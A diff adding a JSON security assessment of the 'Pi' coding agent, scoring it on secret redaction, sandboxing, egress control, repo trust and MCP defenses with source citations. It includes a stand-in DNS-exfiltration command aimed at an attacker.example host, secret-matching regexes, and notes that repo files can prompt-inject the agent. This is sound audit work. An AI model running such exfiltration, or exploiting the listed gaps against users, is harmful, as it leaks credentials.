@@ -1,0 +1,296 @@
+{
+  "_instructions": {
+    "allowedStatuses": ["present", "partial", "planned", "absent", "unknown"],
+    "statusWeights": {
+      "present": 1,
+      "partial": 0.5,
+      "planned": 0.25,
+      "absent": 0,
+      "unknown": 0
+    },
+    "notes": "Fill out the agent block and each criterion entry below. Use `unknown` for anything not verifiable from source or public documentation."
+  },
+  "agent": {
+    "id": "pi",
+    "name": "Pi",
+    "shortName": "Pi",
+    "url": "https://github.com/badlogic/pi-mono",
+    "stack": "TypeScript (npm-workspaces monorepo, Node >= 22), in-house TUI, Rust env daemon, Gondolin/QEMU microVMs for p2 sandboxes",
+    "posture": "Trust the user and the repo — security out of scope by design, concentrated in p2/p3 server products",
+    "summary": "Pi (upstream of oh-my-pi) is a minimal, extensible coding-agent harness whose SECURITY.md explicitly places sandboxing and prompt injection out of scope: 'the Pi coding agent intentionally does not have a sandbox'. The coding agent itself has zero secret handling (full process.env inheritance into bash, no output scanning, no session scrubbing, no wire masking, no path containment, stdio MCP servers inherit API keys). Security investment is concentrated elsewhere: a real fail-closed project-trust gate for repo tooling, p2/p3 loopback servers with Host/Origin/Sec-Fetch/CSP validation and hashed bearer tokens, and p2's Gondolin microVM sandboxes with a host-side secret-injecting egress proxy where the guest only ever sees placeholders. Notably, oh-my-pi (the fork) adds content-level defenses that upstream Pi deliberately declines to carry.",
+    "lastReviewed": "2026-11-25",
+    "isClosedSource": false
+  },
+  "evaluations": [
+    {
+      "criterionId": "detection-engine",
+      "name": "Detection engine",
+      "category": "detection",
+      "weight": 2,
+      "description": "Runtime secret detection engine scanning text for vendor tokens, private keys, and high-entropy credentials.",
+      "status": "partial",
+      "shortNote": "p2 log redactor regexes only; no entropy or vendor catalogue.",
+      "detail": "apps/p2/src/runtime/logs.ts:13-14 defines a key-name SENSITIVE regex (api-key/token/secret/password/authorization/cookie families) and :110 has one hardcoded vendor rule (\\bsk-[A-Za-z0-9_-]+\\b); the same key list appears in packages/coding-agent/src/core/bug-report.ts:20. Negative greps for entropy/shannon/gitleaks/trufflehog/detect-secrets/BEGIN RSA-PRIVATE-KEY returned only a test-fixture redaction marker — no entropy scoring, no vendor-token catalogue, no private-key parsing."
+    },
+    {
+      "criterionId": "agent-callable-scan-tool",
+      "name": "Agent-callable secret-scan tool",
+      "category": "detection",
+      "weight": 1,
+      "description": "Exposes a dedicated secret scanner tool the model can invoke to audit user codebases or git history with redacted findings.",
+      "status": "absent",
+      "shortNote": "Fixed tool surface (bash/edit/grep/...); no scanner.",
+      "detail": "The agent tool surface is fixed: packages/coding-agent/src/core/tools/ (bash, edit, find, grep, ls, powershell, read, write, truncate) and packages/durable/src/tools/ — no scanner anywhere. Negative greps for secret-scan/credential-scan/leak-detect constructs across all TypeScript returned zero non-fixture hits."
+    },
+    {
+      "criterionId": "tool-output-file-scan",
+      "name": "Tool-output & file-read scan",
+      "category": "detection",
+      "weight": 2,
+      "description": "Scans shell output, file views, grep hits, and MCP responses before returning content to the model context.",
+      "status": "absent",
+      "shortNote": "Output sanitized for display only; never scanned for secrets.",
+      "detail": "packages/coding-agent/src/core/bash-executor.ts:79-81 applies sanitizeBinaryOutput(stripAnsi(rawText)) — a display sanitizer, not a secret scanner. grep.ts, find.ts, read.ts hand results straight to the model; MCP results run through the tool pipeline (packages/coding-agent/src/extensions/mcp/index.ts:20) with no built-in content filter. Negative greps for redact/scrub/mask in packages/coding-agent/src/core/tools/ returned zero hits; packages/ai/src hits are provider redacted_thinking plumbing only."
+    },
+    {
+      "criterionId": "sensitive-path-redaction",
+      "name": "Sensitive-path whole-value redaction",
+      "category": "detection",
+      "weight": 1,
+      "description": "Recognizes credential-bearing paths (such as `.env` files and key stores) and redacts all values while preserving key structure.",
+      "status": "partial",
+      "shortNote": "p2 scrubs its own credential files; no .env/keystore recognizer.",
+      "detail": "apps/p2/src/runtime/logs.ts:60-70 recognizes a fixed list of pi's own credential files (auth.json, owner-token.txt, sandbox-secrets.json, ...) and :93-98 replaces whole values longest-first, but there is no .env/.npmrc/.ssh/keystore path recognizer and no key-structure-preserving redaction in the coding agent. packages/coding-agent/src/core/bug-report.ts:27-48 (redactUrl) strips userinfo and sensitive query params for report bundles only."
+    },
+    {
+      "criterionId": "json-key-drop",
+      "name": "JSON key-drop",
+      "category": "detection",
+      "weight": 1,
+      "description": "Inspects structured JSON tool responses and drops values under credential-shaped keys (`apiKey`, `sessionToken`, `privateKey`, etc.).",
+      "status": "partial",
+      "shortNote": "Key-drop exists for bug reports and p2 logs; not on tool responses.",
+      "detail": "packages/coding-agent/src/core/bug-report.ts:20 defines SENSITIVE_KEY and :50-59 redactJsonValue drops values under credential-shaped keys — but exported symbols are used only for bug-report bundles. apps/p2/src/runtime/logs.ts:47-55 recurses JSON marking sensitive-key values for the log buffer. Tool results and MCP responses are untouched."
+    },
+    {
+      "criterionId": "known-value-registry",
+      "name": "Known-value registry",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Maintains an in-memory registry of active session/provider secrets to guarantee exact-literal scrubbing across all surfaces.",
+      "status": "partial",
+      "shortNote": "p2 LogRedactor registry protects diagnostics only.",
+      "detail": "apps/p2/src/runtime/logs.ts:17-25 implements LogRedactor with a Set of registered secret literals and longest-first whole-value replacement (:93-98), populated from SENSITIVE-matching env vars (:58) and data-dir config files; plugins (session-workers.ts:76, logins.ts:260, secrets.ts:78) register values. Scope is the diagnostics/log buffer only — packages/coding-agent has no registry at all, and agent surfaces (tool results, provider wire) are unprotected."
+    },
+    {
+      "criterionId": "learned-secret-memory",
+      "name": "Learned-secret memory",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Remembers previously judged secrets via non-reversible digests so they stay scrubbed even in false-positive-suppressed code reads.",
+      "status": "absent",
+      "shortNote": "No digest-based store; fingerprints are file-identity caches.",
+      "detail": "Negative greps for learned-secret/digest constructs returned zero. LogRedactor.#fingerprints (apps/p2/src/runtime/logs.ts:20,74-85) caches file identity (ino:mtimeNs) to skip re-reads and holds raw values — not a learned-secret store. The only SHA-256-of-secret uses are bearer-token hashing at rest (apps/p3/src/api/v1/server.ts:157-159) and config-revision hashing — neither is secret memory."
+    },
+    {
+      "criterionId": "provider-wire-mask",
+      "name": "Provider-wire last-resort mask",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Scans the final outbound LLM API request body before transmission to catch anything that slipped upstream — including user-pasted secrets.",
+      "status": "absent",
+      "shortNote": "No request-body hook on the provider path.",
+      "detail": "packages/ai/src contains zero secret-redaction code (all 47 redact/scrub/mask hits are Anthropic redacted_thinking payload plumbing). The undici dispatcher (packages/coding-agent/src/core/http-dispatcher.ts:81-100) is installed for HTTP/1.1 and idle-timeout reasons only — no onRequest interceptor, no pre-transmission scan. Negative greps for preRequest/onRequest/interceptor in the provider layer returned none."
+    },
+    {
+      "criterionId": "subprocess-env-control",
+      "name": "Subprocess env control",
+      "category": "runtime",
+      "weight": 2,
+      "description": "Restricts which parent environment variables are inherited by spawned shell commands and child tools.",
+      "status": "partial",
+      "shortNote": "Full process.env inheritance; only stale PI_* vars reset.",
+      "detail": "packages/coding-agent/src/utils/shell.ts:201-213 returns {...process.env}; packages/coding-agent/src/core/tools/bash.ts:226-231 deletes only PI_SESSION_ID/PI_SESSION_FILE/PI_PROVIDER/PI_MODEL/PI_REASONING_LEVEL — and :232-242 re-injects them when exposeSessionEnvironment is on, so this is a stale-value reset, not redaction. Provider API keys flow into every child command. The inheritEnv machinery exists (packages/mcp/src/transports/stdio.ts:100) but negative grep for inheritEnv:false in packages/coding-agent returned zero hits."
+    },
+    {
+      "criterionId": "injection-boundary-sanitizer",
+      "name": "Injection & content-boundary sanitizer",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Neutralizes forged system delimiters, ChatML tokens, zero-width characters, and homoglyphs in untrusted external and repo content.",
+      "status": "partial",
+      "shortNote": "Control/format-char stripping on filenames/URLs; injection out of scope.",
+      "detail": "packages/chord/src/node/tui/actions.ts:156-182 rejects/strip control and format characters (bidirectional, zero-width) in attachable file paths; packages/coding-agent/src/utils/web-url.ts:14-20 strips control characters from displayed URLs; packages/ai/src/utils/sanitize-unicode.ts:21-25 fixes unpaired surrogates for JSON robustness. But there is no boundary wrapping of untrusted content, no ChatML/control-token defanging (ChatML hits are llama.cpp test fixtures), and negative greps for homoglyph/confusable returned zero. SECURITY.md:21-22 disclaims the threat outright: AGENTS.md content 'can be used to prompt inject the coding agent trivially and this cannot be protected against.'"
+    },
+    {
+      "criterionId": "redos-guard",
+      "name": "ReDoS guard on user regex",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Prevents catastrophic regex backtracking (DoS or scanner disarm) from user-supplied or workspace-supplied detection rules.",
+      "status": "partial",
+      "shortNote": "grep delegates to ripgrep's linear engine; other regex paths unguarded.",
+      "detail": "The one model-supplied regex surface (grep) is delegated to ripgrep's linear-time Rust engine (packages/coding-agent/src/core/tools/grep.ts:163-165) with literal mode (--fixed-strings) and match/byte caps (:45). But apps/p2/plugins/envs/sandbox/p2-sandbox.mjs:492 builds new RegExp from user-supplied host patterns and apps/p2/src/hosts/principals.ts regexes are unbounded; negative greps for ReDoS/RE2/regex-timeout defenses returned zero functional hits."
+    },
+    {
+      "criterionId": "reversible-tokenization",
+      "name": "Reversible tokenization",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Allows agents to reference or pass secrets via opaque handles without holding plaintext, preventing write-back corruption.",
+      "status": "partial",
+      "shortNote": "p2 sandbox proxy swaps host-side credentials for VM placeholders.",
+      "detail": "apps/p2/plugins/envs/sandbox/p2-sandbox.mjs:4-7 describes the pattern: 'the supervisor's HTTP proxy puts them into outbound request headers for their hosts, while the VM only sees placeholders'; :460-478 extends placeholders to env aliases and a git credential helper via GIT_CONFIG_* ('so nothing is written in the VM'); apps/p2/plugins/envs/secrets.ts:27-28 keeps SecretMeta value-free. This is env/HTTP-scoped sandbox infrastructure — packages/coding-agent has no opaque-handle mechanism for tool arguments."
+    },
+    {
+      "criterionId": "ignore-file-boundary",
+      "name": "Ignore-file as secret boundary",
+      "category": "egress",
+      "weight": 1,
+      "description": "Uses VCS ignore rules (`.gitignore`) as an automatic fence keeping untracked `.env` files out of both git history and agent context.",
+      "status": "present",
+      "shortNote": "grep/find fence via ripgrep/fd; nested-ignore regression test.",
+      "detail": "packages/coding-agent/src/core/tools/grep.ts:40,90 and find.ts:36 respect .gitignore via ripgrep/fd (find.ts:187-203 handles nested-repo boundary semantics with --no-require-git); pinned by regression test packages/coding-agent/test/suite/regressions/3303-find-nested-gitignore.test.ts:78. Caveat noted: bash/read/edit are unaffected — direct reads of ignored files remain unimpeded."
+    },
+    {
+      "criterionId": "os-kernel-sandboxing",
+      "name": "OS / kernel sandboxing",
+      "category": "egress",
+      "weight": 2,
+      "description": "Isolates agent subprocesses using native OS/kernel sandboxing primitives (e.g., Landlock/bubblewrap on Linux, Seatbelt on macOS, AppContainers/Job Objects/WFP on Windows).",
+      "status": "partial",
+      "shortNote": "Coding agent deliberately unsandboxed; microVM/Node-permission tiers elsewhere.",
+      "detail": "SECURITY.md:6-9: 'Pi is a coding agent that runs locally within the security boundary of the user'; :50 lists sandboxing out of scope — 'the Pi coding agent intentionally does not have a sandbox'. bash.ts:406 spawns with no confinement. Isolation exists for other substrates: p2 environments are Gondolin/QEMU microVMs (apps/p2/plugins/envs/sandbox/p2-sandbox.sh:36-39 gates /dev/kvm; p2-sandbox.mjs:362-379 per-sandbox qcow2, tmpfs, resource caps); the Chord TUI child runs under Node's permission model with nothing allowed (packages/chord/src/node/tui/sandbox.ts:2-17); codemode sandboxes JS in QuickJS-WASM (packages/codemode/src/runtime/vm.ts:172). Negative greps for landlock/seccomp/bubblewrap/seatbelt/bwrap/unshare returned zero functional hits."
+    },
+    {
+      "criterionId": "brokered-egress-isolation",
+      "name": "Brokered egress isolation",
+      "category": "egress",
+      "weight": 2,
+      "description": "Isolates outbound network calls through an allowlisted loopback proxy and credential broker that blocks private/metadata IPs and unauthorized hosts.",
+      "status": "present",
+      "shortNote": "p2 host-side proxy: default-deny hosts, pre-DNS check, host-side secrets.",
+      "detail": "apps/p2/plugins/envs/sandbox/p2-sandbox.mjs:133-134 defaults allowHosts to [] (default-deny — 'Gondolin allows every host when it is omitted'); :355-360 runs isRequestAllowed on the hostname before host-side DNS resolution, closing the DNS-leak path (curl http://<secret>.attacker.example); :484-494 pattern matcher; secrets injected host-side (:348-353) and apps/p2/plugins/envs/secrets.ts:86 enforces every secret host is in allowHosts. Caveat: hostname-pattern policy with no explicit private-IP/metadata-IP rule; packages/coding-agent itself has no egress proxy (http-dispatcher.ts:45-50 only honors configured proxy vars)."
+    },
+    {
+      "criterionId": "tool-url-credential-guard",
+      "name": "Tool-URL credential egress guard",
+      "category": "egress",
+      "weight": 1,
+      "description": "Inspects outbound URL query parameters on model-chosen fetch/download/MCP requests and aborts before dialing if a secret or high-entropy token is detected.",
+      "status": "absent",
+      "shortNote": "Userinfo guards are inbound/browser only; MCP URLs unscreened.",
+      "detail": "The only userinfo/query guards are on p2's own inbound server (packages/chord/src/node/http/node.ts:115 refuses URL userinfo) and browser-open paths (packages/chord/src/node/tui/actions.ts:184-193); redaction of URL secrets in logs is post-hoc (apps/p2/src/runtime/logs.ts:30-31). MCP HTTP servers connect with whatever URL/headers the config carries (packages/coding-agent/src/extensions/mcp/runtime.ts:106-111). Negative greps: 52 URL userinfo/searchParams hits, none a pre-dial guard on model-chosen egress; 169.254/metadata.google returned zero."
+    },
+    {
+      "criterionId": "repo-tooling-trust-gate",
+      "name": "Repo-tooling trust gate",
+      "category": "repo-trust",
+      "weight": 2,
+      "description": "Refuses to execute repository-defined MCP servers, configs, or scheduled tasks until the operator explicitly trusts the workspace.",
+      "status": "present",
+      "shortNote": "Persistent per-directory trust gate, deny-by-default, wired at consumers.",
+      "detail": "packages/coding-agent/src/core/trust-manager.ts:30-39 gates settings.json, mcp.json, extensions, skills, prompts, themes, SYSTEM.md/APPEND_SYSTEM.md behind explicit trust; project-trust.ts:88-90,97 denies by default without UI or on dismissal; persistence is lockfile-protected (trust-manager.ts:154). Consumers enforce: extensions/mcp/config.ts:140 loads project mcp.json only when trusted; resource-loader.ts:542 forces untrusted bootstrap settings; package-manager.ts:1984 requires --approve for local package config changes."
+    },
+    {
+      "criterionId": "config-security-floor",
+      "name": "Config security floor",
+      "category": "repo-trust",
+      "weight": 2,
+      "description": "Prevents checked-in repository or workspace configuration files from weakening security controls below the user/system baseline.",
+      "status": "partial",
+      "shortNote": "MCP auth scoping is a real floor; general settings merge favors project.",
+      "detail": "packages/coding-agent/src/core/settings-manager.ts:503 merges with project precedence ('project/overrides take precedence', :144) and no security floor — a checked-in .pi/settings.json can lower most controls. The one real floor: extensions/mcp/config.ts:125-128 refuses auth in project-scope mcp.json ('auth is only allowed in the global mcp.json') and :100-112 restricts project entries to enabled-only overrides. p2 enforces a stronger floor (apps/p2/plugins/mcp/project.ts:23-31: owner entries win, stdio-only, no auth/oauth, no env expansion) but that covers p2's product surface, not the coding agent's settings."
+    },
+    {
+      "criterionId": "git-config-write-guard",
+      "name": ".git/* & config write-guard",
+      "category": "repo-trust",
+      "weight": 2,
+      "description": "Hard-blocks agent writes to `.git/hooks`, `.git/config`, and workspace/agent configuration files to prevent persistence or self-disarming.",
+      "status": "absent",
+      "shortNote": "No guard; file tools resolve any path and write.",
+      "detail": "write.ts/edit.ts resolve any path via resolveToCwd (packages/coding-agent/src/core/tools/path-utils.ts:48-50, plain node:path resolve) and write unguarded. Negative greps for .git/hooks/.git/config guard logic returned 4 hits, none a guard (test fixtures and p2 workspace read-API refusals). The only write-side fence in the tree (p2-sandbox.mjs:191-192, sandbox host dirs must not hold ~/.pi) protects pi's own directory, not .git."
+    },
+    {
+      "criterionId": "strict-tls",
+      "name": "Strict TLS (no global bypass)",
+      "category": "egress",
+      "weight": 1,
+      "description": "Enforces TLS certificate verification on outbound provider and tool requests without exposing a global TLS-disable flag.",
+      "status": "partial",
+      "shortNote": "No disable flag in shipped code, but no active enforcement either.",
+      "detail": "TLS verification is the Node/undici default (dispatchers at packages/coding-agent/src/core/http-dispatcher.ts:86-99 and apps/p2/src/runtime/fetch.ts:26-41 never touch TLS options), and negative greps found no shipped NODE_TLS_REJECT_UNAUTHORIZED or rejectUnauthorized:false (the sole instances are a test with a throwaway self-signed cert, apps/p2/test/p2/fetch.test.ts:32-33). Positive: packages/mcp rejects insecure http OAuth endpoints (packages/mcp/test/oauth.test.ts:523-524 asserts OAuthInsecureEndpointError). But nothing pins verification, and SECURITY.md:54 disclaims untrusted-MITM-proxy risk."
+    },
+    {
+      "criterionId": "symlink-path-containment",
+      "name": "Symlink & path-traversal containment",
+      "category": "repo-trust",
+      "weight": 2,
+      "description": "Resolves symlinks (`EvalSymlinks` / `O_NOFOLLOW`) and canonicalizes paths before file reads or edits so malicious repo symlinks or `../../` traversals cannot escape the workspace.",
+      "status": "partial",
+      "shortNote": "p2 workspace views confine; coding-agent tools resolve freely.",
+      "detail": "packages/coding-agent/src/core/tools/path-utils.ts:48-50 (resolveToCwd) is plain node:path resolve — no realpath, no workspace bound; paths escape cwd freely. realpathSync exists (packages/coding-agent/src/utils/paths.ts:28-34) but is used for trust-store keys and dedup, not containment. p2's workspace layer canonicalizes and confines (apps/p2/plugins/workspace/environment.ts:48-52, 61-74, 88-100 openConfined) while explicitly disclaiming it as a security boundary against hostile environments. Negative greps: O_NOFOLLOW zero hits repo-wide."
+    },
+    {
+      "criterionId": "os-enforced-network-isolation",
+      "name": "OS-enforced network / raw-socket isolation",
+      "category": "egress",
+      "weight": 2,
+      "description": "Confines child processes at the OS/kernel network-namespace or firewall layer so proxy-unaware binaries, raw sockets, and non-HTTP protocols cannot bypass the egress proxy.",
+      "status": "partial",
+      "shortNote": "Full virtualization for p2 sandboxes only; nothing for the coding agent.",
+      "detail": "p2 microVM guests have no network path except the host-side HTTP hooks (apps/p2/plugins/envs/sandbox/p2-sandbox.mjs:362-379 VM.create with httpHooks; DNS closed pre-resolution at :358-360), so proxy-unaware binaries cannot route around the allowlist — but only for VM sandboxes. There is no network namespace, firewall rule, or unshare integration anywhere; negative greps for unshare/netns/iptables/nftables returned zero functional hits. packages/coding-agent has zero network isolation for bash children."
+    },
+    {
+      "criterionId": "mcp-tool-poisoning-defense",
+      "name": "MCP tool-poisoning & rug-pull defense",
+      "category": "repo-trust",
+      "weight": 2,
+      "description": "Pins MCP tool schemas after connection to detect mid-session description mutations ('rug-pulls') and isolates local stdio MCP servers inside the same sandbox and stripped env as shell tools.",
+      "status": "absent",
+      "shortNote": "Fresh listTools trusted each connect; stdio servers inherit full env.",
+      "detail": "packages/coding-agent/src/extensions/mcp/runtime.ts:388,434 calls listTools() fresh and trusts whatever is returned — no hash, pin, or drift check; on tools/list_changed (:382-384) new schemas are adopted unreviewed. Stdio children: runtime.ts:113-123 builds env from config only and omits inheritEnv, so packages/mcp/src/transports/stdio.ts:100 falls through to {...process.env, ...env} — API keys inherited; spawned detached with no sandbox, and apps/p2/plugins/mcp/contract.ts:121 documents stdio MCP 'runs unsandboxed on the p2 host'. The only defenses are argument validation against declared schemas (packages/ai/src/utils/validation.ts:5) and name-collision rejection (extensions/mcp/config.ts:119-123). Negative greps for rug-pull/schema-pin constructs returned zero."
+    },
+    {
+      "criterionId": "at-rest-session-scrubbing",
+      "name": "At-rest session & log scrubbing",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Scrubs secrets from both tool results and assistant-authored tool inputs (bash commands, grep patterns, edit bodies) before persisting to local SQLite/JSONL session stores.",
+      "status": "absent",
+      "shortNote": "Sessions persist verbatim; redaction covers only the log buffer.",
+      "detail": "packages/coding-agent/src/core/session-manager.ts contains no redaction code — the only sanitize is a display-name newline strip (:1327). Tool results and assistant tool inputs reach the JSONL store as produced; exports render raw content (session-export.ts, export-html/). p2's LogRedactor (apps/p2/src/runtime/logs.ts:1) redacts 'before a line enters a bounded source buffer' — logs only, sessions unscrubbed."
+    },
+    {
+      "criterionId": "terminal-escape-sanitization",
+      "name": "Terminal-escape injection sanitization",
+      "category": "runtime",
+      "weight": 1,
+      "description": "Strips dangerous terminal control sequences (OSC-52 clipboard writes, DCS/Sixel, 8-bit C1 controls) from tool output while preserving safe ANSI CSI color.",
+      "status": "partial",
+      "shortNote": "Wholesale OSC/CSI strip for width safety; no DCS/Sixel handling.",
+      "detail": "packages/coding-agent/src/utils/ansi.ts:29-43 regexes remove OSC (to BEL/ESC\\e/0x9c terminator) and CSI sequences wholesale, applied to shell output (bash-executor.ts:81) plus sanitizeBinaryOutput dropping C0 controls (shell.ts:221-224). This is strip-everything for width-calculation safety, not selective sanitization preserving color; negative greps for DCS/Sixel returned zero handling. Adjacent positives: OSC 133 markers suppressed in TUI, OSC 52 clipboard gated behind injected handlers (packages/tui/test/tui-alt-screen.test.ts:1593-1614)."
+    },
+    {
+      "criterionId": "local-daemon-api-hardening",
+      "name": "Local daemon / headless API hardening",
+      "category": "egress",
+      "weight": 1,
+      "description": "Hardens local HTTP/WebSocket/ACP server modes against DNS rebinding and CSRF by binding strictly to `127.0.0.1`, requiring per-session auth tokens, and validating `Origin`/`Host` headers.",
+      "status": "present",
+      "shortNote": "Loopback bind, Host/Origin/Sec-Fetch/CSP validation, hashed bearer tokens.",
+      "detail": "apps/p2/src/hosts/server.ts:291 binds 127.0.0.1; apps/p2/src/hosts/principals.ts:20-37 refuses foreign Host values (DNS-rebinding defense), :40-41 validates Origin, :51-56 checks Sec-Fetch-Site/Sec-Fetch-Dest (clickjacking), :103-120 emits a locked-down CSP (default-src 'none', frame-ancestors); enforcement wired at server.ts:728-767. p3 adds hashed bearer tokens: apps/p3/src/api/v1/server.ts:157-167 SHA-256 hashToken with constant-time matchesHash ('what leaks from a store is no credential'), 127.0.0.1 bind (apps/p3/src/server.ts:131), and a Unix-socket control channel with 0700 data dir (apps/p3/src/local-socket.ts:4, files.ts:92-95)."
+    },
+    {
+      "criterionId": "telemetry-diagnostic-egress",
+      "name": "Telemetry & crash-report egress hygiene",
+      "category": "egress",
+      "weight": 1,
+      "description": "Prevents background exfiltration of prompts, workspace paths, or secrets via analytics, OTLP traces, or crash reporters: zero default-on uploads (fail-closed opt-in) or scrubbed payloads that strictly honor kill-switches.",
+      "status": "partial",
+      "shortNote": "Scrubbed, user-initiated bug reports; default-on version ping.",
+      "detail": "Zero analytics/OTLP/crash-reporter clients (posthog/sentry/otlp negative greps returned none; packages/telemetry is a transport-free interface with noop/memory backends). p2 telemetry is local, opt-in, and owner-gated (apps/p2/plugins/telemetry/server.ts:33-49). Outbound diagnostics are user-initiated and scrubbed via packages/coding-agent/src/core/bug-report.ts (redactUrl/redactJsonValue) with PI_OFFLINE honored (apps/p2/modes/interactive/bug-report.ts:56). The residual default-on egress is the version check: packages/coding-agent/src/utils/version-check.ts:57-69 fetches pi.dev/api/latest-version with a version-only User-Agent, opt-out via PI_OFFLINE (:55)/PI_SKIP_VERSION_CHECK (:98)."
+    }
+  ]
+}
